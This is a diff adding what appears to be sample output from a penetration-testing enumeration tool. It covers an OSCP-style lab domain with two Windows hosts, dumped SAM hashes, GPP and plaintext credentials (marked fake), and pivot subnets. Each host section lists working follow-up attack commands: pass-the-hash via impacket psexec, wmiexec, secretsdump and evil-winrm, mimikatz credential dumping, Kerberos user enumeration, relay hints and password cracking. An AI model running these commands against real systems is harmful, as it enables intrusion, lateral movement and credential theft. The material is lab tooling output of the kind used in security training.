@@ -1,0 +1,133 @@
+
+
+━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━
+ MS01  192.168.50.141  Windows Server 2022 Build 20348 x64  domain oscp.exam · signing OFF · SMBv1 off
+━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━
+
+── PORTS (3) ·  tcp, from nmap ─────────────────────────────────────────────────────────────────────
+          135  msrpc
+          445  microsoft-ds
+         5985  http          Microsoft HTTPAPI httpd 2.0
+
+── NOTABLE ·  worth a look, not proven vulnerable ──────────────────────────────────────────────────
+  # SMB signing not required
+    relay candidate: ntlmrelayx with a coercion (PetitPotam/printerbug)
+
+── LOGINS ·  hash 3c3c3c3c3c3c3c3c3c3c3c3c3c3c3c3c ─────────────────────────────────────────────────
+  [+] SMB     445  Administrator (local)  (hash)  Pwn3d!  LOCAL ADMIN · Pwn3d on smb/wmi is the real
+                                                         admin test
+  [+] WMI     135  Administrator (local)  (hash)  Pwn3d!  LOCAL ADMIN · Pwn3d on smb/wmi is the real
+                                                         admin test
+  [+] WINRM  5985  Administrator (local)  (hash)  Pwn3d!  SHELL · user, via Remote Management Users
+                                                         (or admin)
+
+── SHARES ·  with the cred that worked ─────────────────────────────────────────────────────────────
+  ADMIN$     READ,WRITE  Remote Admin
+  C$         READ,WRITE  Default share
+  IPC$       READ        Remote IPC
+
+── PASSWORD POLICY ·  1 lines ──────────────────────────────────────────────────────────────────────
+  no lockout — spray freely (min len 7)
+
+── LOGGED-ON USERS ·  3 lines ──────────────────────────────────────────────────────────────────────
+  OSCP\celia.almeda              logon_server: DC01
+  MS01\Mary.Williams             logon_server: MS01
+  OSCP\MS01$                     logon_server: 
+
+── NETWORK INTERFACES ·  1 lines ───────────────────────────────────────────────────────────────────
+  DUAL-HOMED → pivot subnet(s): 10.10.50.0/24 (via 10.10.50.141)
+
+── LOOT: SAM HASHES (LOCAL) ·  crack or pass these ─────────────────────────────────────────────────
+  Administrator:500:aad3b435b51404eeaad3b435b51404ee:3c3c3c3c3c3c3c3c3c3c3c3c3c3c3c3c:::
+  Guest:501:aad3b435b51404eeaad3b435b51404ee:31d6cfe0d16ae931b73c59d7e0c089c0:::
+  DefaultAccount:503:aad3b435b51404eeaad3b435b51404ee:31d6cfe0d16ae931b73c59d7e0c089c0:::
+  WDAGUtilityAccount:504:aad3b435b51404eeaad3b435b51404ee:a1a1a1a1a1a1a1a1a1a1a1a1a1a1a1a1:::
+  Mary.Williams:1002:aad3b435b51404eeaad3b435b51404ee:9a9a9a9a9a9a9a9a9a9a9a9a9a9a9a9a:::
+  support:1003:aad3b435b51404eeaad3b435b51404ee:b2b2b2b2b2b2b2b2b2b2b2b2b2b2b2b2:::
+  svc_backup:1004:aad3b435b51404eeaad3b435b51404ee:c3c3c3c3c3c3c3c3c3c3c3c3c3c3c3c3:::
+  web_svc:1005:aad3b435b51404eeaad3b435b51404ee:d4d4d4d4d4d4d4d4d4d4d4d4d4d4d4d4:::
+  helpdesk:1006:aad3b435b51404eeaad3b435b51404ee:e5e5e5e5e5e5e5e5e5e5e5e5e5e5e5e5:::
+  labadmin:1007:aad3b435b51404eeaad3b435b51404ee:f6f6f6f6f6f6f6f6f6f6f6f6f6f6f6f6:::
+
+── LOOT: LSA SECRETS ·  crack or pass these ────────────────────────────────────────────────────────
+  harvested: 3 PLAINTEXT, 1 hash(es) → see loot
+
+── NEXT: USE THE CREDS ·  what the logins above let you run ────────────────────────────────────────
+  SMB/PtH
+    # psexec [PtH] (SYSTEM shell)
+      impacket-psexec MS01/Administrator@192.168.50.141 -hashes :3c3c3c3c3c3c3c3c3c3c3c3c3c3c3c3c
+    # mimikatz (in-memory creds — run from SYSTEM shell)
+      mimikatz.exe "privilege::debug" "sekurlsa::logonpasswords" "exit"
+    # wmiexec [PtH]
+      impacket-wmiexec MS01/Administrator@192.168.50.141 -hashes :3c3c3c3c3c3c3c3c3c3c3c3c3c3c3c3c
+    # secretsdump [PtH] (other hosts)
+      impacket-secretsdump MS01/Administrator@192.168.50.141 -hashes :3c3c3c3c3c3c3c3c3c3c3c3c3c3c3c3c
+  WMI/PtH
+    # wmiexec [PtH]
+      impacket-wmiexec MS01/Administrator@192.168.50.141 -hashes :3c3c3c3c3c3c3c3c3c3c3c3c3c3c3c3c
+  WINRM/PtH
+    # evil-winrm [PtH]
+      evil-winrm -i 192.168.50.141 -u Administrator -H 3c3c3c3c3c3c3c3c3c3c3c3c3c3c3c3c
+
+
+
+━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━
+ DC01  10.10.50.140  Windows Server 2022 Build 20348 x64  domain oscp.exam · signing on · SMBv1 off  [DC]
+━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━
+
+── PORTS (3) ·  tcp, from nmap ─────────────────────────────────────────────────────────────────────
+           53  domain
+           88  kerberos-sec
+          445  microsoft-ds
+
+── LOGINS ·  password FakeCeliaPw77 ────────────────────────────────────────────────────────────────
+  [+] SMB     445  oscp.exam\celia.almeda  valid user
+
+── LOOT: GPP PASSWORDS (SYSVOL) ·  crack or pass these ─────────────────────────────────────────────
+  Password: FakeGppPw1
+  newName: 
+  userName: svc_gpp
+
+── LOOT: GPP AUTOLOGIN (SYSVOL) ·  crack or pass these ─────────────────────────────────────────────
+  Usernames: ['autoadmin']
+  Domains: ['oscp.exam']
+  Passwords: ['FakeAutoPw2']
+
+── NEXT: USE THE CREDS ·  what the logins above let you run ────────────────────────────────────────
+  SMB
+    # smbclient (interactive)
+      smbclient //10.10.50.140/<SHARE> -U 'oscp.exam\celia.almeda%FakeCeliaPw77'
+
+── NEXT: UNCRACKED PORTS ·  recon on what no cred opened ───────────────────────────────────────────
+  53     DNS — try zone transfer: dig axfr @10.10.50.140 oscp.exam
+  88     KERBEROS = Domain Controller. kerbrute userenum --dc 10.10.50.140 -d oscp.exam /usr/share/seclists/Usernames/Names/names.txt  AS-REP roast
+
+
+
+━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━
+  ■ FIN — END OF SCANS  │  SUMMARY & NEXT STEPS BELOW ▼
+━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━
+
+[*] scan complete  —  2/2 targets with credentials
+
+── EXPOSURE ·  per host: best access, and the services that gave it or could ───────────────────────
+  MS01       192.168.50.141   ADMIN        via SMB, WINRM, WMI
+                              open: WinRM 5985
+                              ! SMB signing off (relay)  · dual-homed → 10.10.50.0/24
+  DC01       10.10.50.140     valid cred   via SMB [DC]
+                              open: Kerberos (DC) 88
+
+
+[*] loot
+  [+] PLAINTEXT (5) — use directly, no cracking:
+    [+] Mary.Williams:FakeMaryPw2024
+    [+] Password: FakeGppPw1
+    [+] Passwords: ['FakeAutoPw2']
+    [+] cloudbase-init:FakeCbiPw0123456789
+    [+] oscp.exam\celia.almeda:FakeCeliaPw77
+  [*] NTLM (11) -> pass-the-hash directly, or crack:
+    [*] john --format=NT /tmp/nxc_plus-loot/ntlm_hashes.txt --wordlist=/usr/share/wordlists/rockyou.txt   (hashcat -m 1000)
+
+[!] PIVOT SUBNETS — hidden networks via dual-homed hosts
+  [!] 10.10.50.0/24  via 192.168.50.141
+    [*] # tunnel through 192.168.50.141, then: nxc_plus 10.10.50.0/24 -u <user> -p <pass>
